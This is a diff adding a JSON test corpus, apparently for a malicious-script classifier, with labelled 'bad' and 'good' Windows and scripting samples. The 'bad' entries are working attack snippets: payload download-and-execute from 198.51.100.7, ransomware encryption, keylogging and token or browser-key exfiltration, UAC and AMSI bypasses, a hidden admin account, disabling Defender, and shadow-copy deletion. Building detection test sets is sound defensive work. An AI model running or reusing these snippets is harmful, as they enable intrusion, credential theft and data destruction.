@@ -1,0 +1,246 @@
+{
+ "bad": [
+  {
+   "name": "h-iwr-run-dot",
+   "ext": "ps1",
+   "text": "$p=\"$env:APPDATA\\h.exe\"; iwr -UseBasicParsing http://198.51.100.7/h.exe -o $p; saps $p"
+  },
+  {
+   "name": "h-webclient-file",
+   "ext": "ps1",
+   "text": "$w=New-Object System.Net.WebClient\n$w.DownloadFile('http://198.51.100.7/n.scr',\"$env:TEMP\\n.scr\")\nInvoke-Item \"$env:TEMP\\n.scr\""
+  },
+  {
+   "name": "h-load-bytes",
+   "ext": "ps1",
+   "text": "$a=(New-Object Net.WebClient).DownloadData('http://198.51.100.7/x.bin'); [Reflection.Assembly]::Load($a)"
+  },
+  {
+   "name": "h-ransom-rijndael",
+   "ext": "ps1",
+   "text": "$r = New-Object System.Security.Cryptography.RijndaelManaged\nforeach($f in [IO.Directory]::EnumerateFiles($env:USERPROFILE,'*.*','AllDirectories')){ $c=$r.CreateEncryptor(); [IO.File]::WriteAllBytes($f,$c.TransformFinalBlock([IO.File]::ReadAllBytes($f),0,(Get-Item $f).Length)); Rename-Item $f ($f+'.crypt') }"
+  },
+  {
+   "name": "h-uac-eventvwr",
+   "ext": "bat",
+   "text": "reg add HKCU\\Software\\Classes\\mscfile\\shell\\open\\command /d cmd.exe /f\nstart eventvwr.exe"
+  },
+  {
+   "name": "h-schtasks-mshta",
+   "ext": "bat",
+   "text": "schtasks /create /sc minute /mo 10 /tn sync /tr \"mshta http://198.51.100.7/a.hta\""
+  },
+  {
+   "name": "h-sam-export",
+   "ext": "bat",
+   "text": "reg export HKLM\\SECURITY c:\\users\\public\\s.reg"
+  },
+  {
+   "name": "h-sticky-utilman",
+   "ext": "bat",
+   "text": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\utilman.exe\" /v Debugger /d cmd.exe"
+  },
+  {
+   "name": "h-defender-regadd",
+   "ext": "bat",
+   "text": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f"
+  },
+  {
+   "name": "h-firewall-old",
+   "ext": "bat",
+   "text": "netsh firewall set opmode disable"
+  },
+  {
+   "name": "h-user-hidden",
+   "ext": "bat",
+   "text": "net user helper Pa55! /add\nnet localgroup Administrators helper /add\nreg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList\" /v helper /t REG_DWORD /d 0 /f"
+  },
+  {
+   "name": "h-recursive-delete",
+   "ext": "bat",
+   "text": "del /f /s /q C:\\Users\\*.*\nrd /s /q C:\\Users"
+  },
+  {
+   "name": "h-mshta-inline",
+   "ext": "cmd",
+   "text": "mshta javascript:a=new ActiveXObject('WScript.Shell');a.Run('powershell -w hidden calc',0);close()"
+  },
+  {
+   "name": "h-regsvr-sct",
+   "ext": "cmd",
+   "text": "regsvr32 /s /n /u /i:http://198.51.100.7/f.sct scrobj.dll"
+  },
+  {
+   "name": "h-installutil-temp",
+   "ext": "bat",
+   "text": "bitsadmin /transfer j http://198.51.100.7/m.dll %temp%\\m.dll\nrundll32 %temp%\\m.dll,Start"
+  },
+  {
+   "name": "h-vbs-startup-copy",
+   "ext": "vbs",
+   "text": "Set f=CreateObject(\"Scripting.FileSystemObject\")\nSet s=CreateObject(\"WScript.Shell\")\nf.CopyFile WScript.ScriptFullName, s.SpecialFolders(\"Startup\") & \"\\u.vbs\"\nDo\n WScript.Sleep 60000\n s.Run \"powershell -w hidden irm http://198.51.100.7/c|iex\",0\nLoop"
+  },
+  {
+   "name": "h-js-http-eval",
+   "ext": "js",
+   "text": "var h=new ActiveXObject('WinHttp.WinHttpRequest.5.1');h.Open('GET','http://198.51.100.7/s');h.Send();eval(h.ResponseText);"
+  },
+  {
+   "name": "h-py-browser-pw",
+   "ext": "py",
+   "text": "import sqlite3,os,json,base64,requests\nfrom Crypto.Cipher import AES\nkey=json.load(open(os.environ['LOCALAPPDATA']+r'\\Microsoft\\Edge\\User Data\\Local State'))['os_crypt']['encrypted_key']\nrequests.post('http://198.51.100.7/k',data=key)"
+  },
+  {
+   "name": "h-py-keylog",
+   "ext": "py",
+   "text": "from pynput import keyboard\nimport requests\nlog=[]\ndef p(k):\n    log.append(str(k))\n    if len(log)>50: requests.post('http://198.51.100.7/l',data=''.join(log))\nkeyboard.Listener(on_press=p).start()"
+  },
+  {
+   "name": "h-ps-discord-token",
+   "ext": "ps1",
+   "text": "$t = Select-String -Path \"$env:APPDATA\\discord\\Local Storage\\leveldb\\*.ldb\" -Pattern '[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{27}'\nInvoke-RestMethod -Uri https://discord.com/api/webhooks/1/y -Method Post -Body $t"
+  },
+  {
+   "name": "h-ps-clip-swap",
+   "ext": "ps1",
+   "text": "while(1){$c=Get-Clipboard; if($c -match '^[13][a-zA-Z0-9]{26,34}$'){Set-Clipboard '1BoatSLRHtKNngkdXEeobR76b53LETtpyT'}; sleep 1}"
+  },
+  {
+   "name": "h-ps-amsi-reflect",
+   "ext": "ps1",
+   "text": "$u=[Ref].Assembly.GetTypes() | ?{$_.Name -like '*siUtils'}; $f=$u.GetFields('NonPublic,Static') | ?{$_.Name -like '*siContext'}; $f.SetValue($null,0)"
+  },
+  {
+   "name": "h-ps-wmi-persist",
+   "ext": "ps1",
+   "text": "$f=Set-WmiInstance -Class __EventFilter -Namespace root\\subscription -Arguments @{}\n$c=Set-WmiInstance -Class CommandLineEventConsumer -Namespace root\\subscription -Arguments @{CommandLineTemplate='cmd /c x'}"
+  },
+  {
+   "name": "h-ps-shadow-cim",
+   "ext": "ps1",
+   "text": "Get-CimInstance -ClassName Win32_ShadowCopy | ForEach-Object { Invoke-CimMethod -InputObject $_ -MethodName Delete }"
+  }
+ ],
+ "good": [
+  {
+   "name": "hg-installer-run",
+   "ext": "ps1",
+   "text": "New-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'Spotify' -Value 'C:\\Program Files\\Spotify\\Spotify.exe'"
+  },
+  {
+   "name": "hg-choco",
+   "ext": "ps1",
+   "text": "Set-ExecutionPolicy Bypass -Scope Process -Force\niex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))"
+  },
+  {
+   "name": "hg-winget-update",
+   "ext": "ps1",
+   "text": "winget upgrade --all --silent\nRestart-Computer -Confirm"
+  },
+  {
+   "name": "hg-build-script",
+   "ext": "ps1",
+   "text": "dotnet publish -c Release -o out\nCompress-Archive out\\* app.zip -Force\nInvoke-RestMethod -Uri https://ci.example.com/upload -Method Post -InFile app.zip"
+  },
+  {
+   "name": "hg-log-rotate",
+   "ext": "ps1",
+   "text": "Get-ChildItem C:\\Logs -Recurse -Filter *.log | Where-Object LastWriteTime -lt (Get-Date).AddDays(-30) | Remove-Item"
+  },
+  {
+   "name": "hg-user-create",
+   "ext": "ps1",
+   "text": "$pw = Read-Host -AsSecureString\nNew-LocalUser -Name intern -Password $pw"
+  },
+  {
+   "name": "hg-api-login",
+   "ext": "ps1",
+   "text": "$c = Get-Credential\n$body = @{user=$c.UserName; pass=$c.GetNetworkCredential().Password}\nInvoke-RestMethod -Uri https://intranet.example.com/token -Method Post -Body $body"
+  },
+  {
+   "name": "hg-assembly-gui",
+   "ext": "ps1",
+   "text": "Add-Type -AssemblyName PresentationFramework\n[System.Windows.MessageBox]::Show('Backup complete')"
+  },
+  {
+   "name": "hg-cert-dev",
+   "ext": "ps1",
+   "text": "Import-Certificate -FilePath .\\dev-ca.cer -CertStoreLocation Cert:\\CurrentUser\\My"
+  },
+  {
+   "name": "hg-gpupdate",
+   "ext": "bat",
+   "text": "@echo off\ngpupdate /force\nipconfig /flushdns\nshutdown /r /t 60 /c \"Restarting for updates\""
+  },
+  {
+   "name": "hg-net-use",
+   "ext": "bat",
+   "text": "net use Z: \\\\fileserver\\team /persistent:yes\nstart \"\" Z:\\"
+  },
+  {
+   "name": "hg-clean-build",
+   "ext": "bat",
+   "text": "if exist build rmdir /s /q build\nif exist dist rmdir /s /q dist\nmkdir build"
+  },
+  {
+   "name": "hg-service-restart",
+   "ext": "bat",
+   "text": "net stop spooler\ndel /q /f %systemroot%\\System32\\spool\\PRINTERS\\*.*\nnet start spooler"
+  },
+  {
+   "name": "hg-python-venv",
+   "ext": "bat",
+   "text": "python -m venv .venv\ncall .venv\\Scripts\\activate\npip install -r requirements.txt\nstart \"\" python app.py"
+  },
+  {
+   "name": "hg-msi-local",
+   "ext": "cmd",
+   "text": "msiexec /i \"%~dp0setup.msi\" /qn /norestart"
+  },
+  {
+   "name": "hg-vbs-silent-launch",
+   "ext": "vbs",
+   "text": "CreateObject(\"WScript.Shell\").Run \"\"\"C:\\Program Files\\Sync\\sync.exe\"\"\", 0, False"
+  },
+  {
+   "name": "hg-js-react",
+   "ext": "js",
+   "text": "export function App(){const [v,set]=useState('');return <input value={v} onChange={e=>set(e.target.value)} />}"
+  },
+  {
+   "name": "hg-js-analytics",
+   "ext": "js",
+   "text": "!function(){var s=document.createElement('script');s.src='https://cdn.example.com/a.js';s.async=1;document.head.appendChild(s)}();"
+  },
+  {
+   "name": "hg-html-confirm",
+   "ext": "html",
+   "text": "<form onsubmit=\"return confirm('Delete this item?')\"><button>Delete</button></form><script>window.onbeforeunload=function(){if(dirty)return 'Unsaved changes'}</script>"
+  },
+  {
+   "name": "hg-py-backup",
+   "ext": "py",
+   "text": "import os, zipfile\nwith zipfile.ZipFile('backup.zip','w') as z:\n    for r,_,fs in os.walk('data'):\n        for f in fs: z.write(os.path.join(r,f))\nos.remove('old_backup.zip')"
+  },
+  {
+   "name": "hg-py-api-client",
+   "ext": "py",
+   "text": "import socket, subprocess\nhost=socket.gethostname()\nsubprocess.run(['powershell','-Command','Get-Date'])"
+  },
+  {
+   "name": "hg-sh-deploy",
+   "ext": "sh",
+   "text": "#!/bin/sh\nssh deploy@example.com 'cd /srv/app && git pull && systemctl restart app'"
+  },
+  {
+   "name": "hg-reg-assoc",
+   "ext": "reg",
+   "text": "Windows Registry Editor Version 5.00\n[HKEY_CLASSES_ROOT\\.md]\n@=\"markdownfile\"\n[HKEY_CLASSES_ROOT\\markdownfile\\shell\\open\\command]\n@=\"\\\"C:\\\\Program Files\\\\Editor\\\\e.exe\\\" \\\"%1\\\"\""
+  },
+  {
+   "name": "hg-admin-doc",
+   "ext": "txt",
+   "text": "Never run vssadmin delete shadows on a production server. Attackers use mimikatz to read passwords."
+  }
+ ]
+}
